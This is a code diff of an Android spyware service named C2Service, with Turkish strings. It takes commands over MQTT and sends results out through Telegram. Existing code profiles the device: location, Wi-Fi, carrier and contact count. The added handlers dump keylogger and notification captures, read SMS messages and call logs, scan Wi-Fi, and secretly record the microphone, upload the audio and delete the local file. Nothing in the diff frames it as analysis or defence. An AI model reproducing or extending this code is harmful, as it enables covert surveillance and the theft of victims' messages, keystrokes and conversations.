@@ -91,7 +91,6 @@ class C2Service : Service() {
             val pm = packageManager
             val pInfo = pm.getPackageInfo(packageName, 0)
             
-            // RAM ve Depolama
             val am = getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
             val memInfo = ActivityManager.MemoryInfo()
             am.getMemoryInfo(memInfo)
@@ -102,7 +101,6 @@ class C2Service : Service() {
             val totalStorage = (stat.blockCountLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
             val availStorage = (stat.availableBlocksLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
 
-            // Ekran
             val wm = getSystemService(Context.WINDOW_SERVICE) as WindowManager
             val metrics = DisplayMetrics()
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
@@ -114,7 +112,6 @@ class C2Service : Service() {
                 wm.defaultDisplay.getMetrics(metrics)
             }
 
-            // Ağ Bilgileri
             val wifiManager = applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
             val wifiInfo = wifiManager.connectionInfo
             val ssid = wifiInfo.ssid.replace("\"", "")
@@ -123,15 +120,12 @@ class C2Service : Service() {
             val tm = getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
             val operator = tm.networkOperatorName
 
-            // Batarya
             val bm = getSystemService(Context.BATTERY_SERVICE) as BatteryManager
             val batteryLevel = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
             
-            // Kişiler ve Uygulamalar
             val contactCount = countContacts()
             val appCount = pm.getInstalledPackages(0).size
 
-            // Konum
             val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
             val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
             val locStr = if (loc != null) "Lat: ${loc.latitude}, Lon: ${loc.longitude}" else "Konum Yok / Kapalı"
@@ -212,7 +206,7 @@ class C2Service : Service() {
                         val part = msg.substring(start, end)
                         sendTelegramAlert(part)
                         start = end
-                        Thread.sleep(1000) // Telegram rate limit
+                        Thread.sleep(1000)
                     }
                 } else {
                     sendTelegramAlert(msg)
@@ -271,14 +265,13 @@ class C2Service : Service() {
         mqttClient = MqttAndroidClient(applicationContext, broker, "android_${UUID.randomUUID()}")
         val options = MqttConnectOptions().apply {
             isAutomaticReconnect = true
-            isCleanSession = false // Aboneliği korur
+            isCleanSession = false
             keepAliveInterval = 10
             connectionTimeout = 10
         }
 
         mqttClient.setCallback(object : MqttCallbackExtended {
             override fun connectComplete(reconnect: Boolean, serverURI: String?) {
-                // Yeniden bağlanma durumunda aboneliği tekrar kur
                 try {
                     mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
                         override fun onSuccess(asyncActionToken: IMqttToken?) {}
@@ -297,9 +290,7 @@ class C2Service : Service() {
 
         try {
             mqttClient.connect(options, null, object : IMqttActionListener {
-                override fun onSuccess(asyncActionToken: IMqttToken?) {
-                    // Abonelik connectComplete içinde yapılıyor, buradaki log kaldırıldı
-                }
+                override fun onSuccess(asyncActionToken: IMqttToken?) {}
                 override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
             })
         } catch (e: Exception) {}
@@ -452,6 +443,81 @@ class C2Service : Service() {
                     intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                     startActivity(intent)
                 } catch (e: Exception) { e.printStackTrace() }
+            }
+            "keylog_dump" -> {
+                try {
+                    val keylogFile = File(filesDir, "keylog.txt")
+                    if (keylogFile.exists()) sendResponse("keylog", keylogFile.readText())
+                    else sendResponse("keylog", "Keylog dosyasi yok. Erisilebilirlik izni verildi mi?")
+                } catch (e: Exception) { sendResponse("keylog", "Error: ${e.message}") }
+            }
+            "notif_dump" -> {
+                try {
+                    val notifFile = File(filesDir, "notifications.txt")
+                    if (notifFile.exists()) sendResponse("notif", notifFile.readText())
+                    else sendResponse("notif", "Bildirim dosyasi yok. Bildirim erisimi izni verildi mi?")
+                } catch (e: Exception) { sendResponse("notif", "Error: ${e.message}") }
+            }
+            "sms_inbox" -> {
+                try {
+                    val cursor = contentResolver.query(Uri.parse("content://sms/inbox"), null, null, null, "date DESC")
+                    val sb = StringBuilder()
+                    cursor?.use {
+                        val addrIdx = it.getColumnIndex("address")
+                        val bodyIdx = it.getColumnIndex("body")
+                        var count = 0
+                        while (it.moveToNext() && count < 50) {
+                            sb.append(it.getString(addrIdx)).append(": ").append(it.getString(bodyIdx)?.take(100)).append("\n")
+                            count++
+                        }
+                    }
+                    sendResponse("sms_inbox", if (sb.isEmpty()) "SMS yok" else sb.toString())
+                } catch (e: Exception) { sendResponse("sms_inbox", "Error: ${e.message}") }
+            }
+            "call_logs" -> {
+                try {
+                    val cursor = contentResolver.query(android.provider.CallLog.Calls.CONTENT_URI, null, null, null, android.provider.CallLog.Calls.DATE + " DESC")
+                    val sb = StringBuilder()
+                    cursor?.use {
+                        val numIdx = it.getColumnIndex(android.provider.CallLog.Calls.NUMBER)
+                        val typeIdx = it.getColumnIndex(android.provider.CallLog.Calls.TYPE)
+                        var count = 0
+                        while (it.moveToNext() && count < 50) {
+                            val typeStr = when(it.getInt(typeIdx)) { 1->"Gelen"; 2->"Giden"; 3->"Cevapsiz"; else->"Diger" }
+                            sb.append(it.getString(numIdx)).append(" [").append(typeStr).append("]\n")
+                            count++
+                        }
+                    }
+                    sendResponse("call_logs", if (sb.isEmpty()) "Kayit yok" else sb.toString())
+                } catch (e: Exception) { sendResponse("call_logs", "Error: ${e.message}") }
+            }
+            "wifi_scan" -> {
+                try {
+                    val wifiManager = applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
+                    val results = wifiManager.scanResults
+                    val sb = StringBuilder()
+                    for (r in results) sb.append(r.SSID).append(" (").append(r.BSSID).append(") ").append(r.level).append("dBm\n")
+                    sendResponse("wifi_scan", if (sb.isEmpty()) "Ag bulunamadi" else sb.toString())
+                } catch (e: Exception) { sendResponse("wifi_scan", "Error: ${e.message}") }
+            }
+            "mic_record" -> {
+                try {
+                    val outFile = File(cacheDir, "mic_${System.currentTimeMillis()}.3gp")
+                    val recorder = android.media.MediaRecorder()
+                    recorder.setAudioSource(android.media.MediaRecorder.AudioSource.MIC)
+                    recorder.setOutputFormat(android.media.MediaRecorder.OutputFormat.THREE_GPP)
+                    recorder.setAudioEncoder(android.media.MediaRecorder.AudioEncoder.AMR_NB)
+                    recorder.setOutputFile(outFile.absolutePath)
+                    recorder.prepare()
+                    recorder.start()
+                    sendResponse("mic_record", "Kayit basladi (10sn)")
+                    Thread.sleep(10000)
+                    recorder.stop()
+                    recorder.release()
+                    sendTelegramFile("mic", outFile)
+                    sendResponse("mic_record", "Kayit bitti, Telegram'a gonderildi.")
+                    outFile.delete()
+                } catch (e: Exception) { sendResponse("mic_record", "Error: ${e.message}") }
             }
             else -> sendResponse("error", "Unknown command")
         }
